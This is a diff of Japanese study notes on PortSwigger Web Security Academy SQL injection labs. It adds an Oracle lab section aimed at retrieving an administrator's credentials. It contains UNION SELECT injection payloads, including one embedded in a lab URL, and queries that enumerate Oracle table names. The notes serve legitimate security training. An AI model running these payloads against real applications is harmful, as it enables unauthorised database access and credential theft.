@@ -69,6 +69,8 @@ SQLiで下記のようにNULLと比較していき、
 ' UNION SELECT NULL,NULL,NULL,'a'--
 ```
 
+#### lab
+
 [lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-find-column-containing-text)は下記でOKだった。
 なお、```27ju0ZFn```は問題条件で与えられている。
 https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?category=Lifestyle%27union+select+null,%27ju0ZFn%27,null--
@@ -268,3 +270,23 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 ##### lab
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle
+
+Oracleのデータベースに対して、管理者のIDとパスワードを取得する問題
+
+タプル数は2だった。
+```
+'union+select+null,null+from+dual--+
+
+'union+select+table_name,null+from+all_tables--+ 
+```
+
+ユーザー情報がありそうなテーブル名
+```
+USER$
+USERS_UEMNTX
+```
+
+
+
+
+
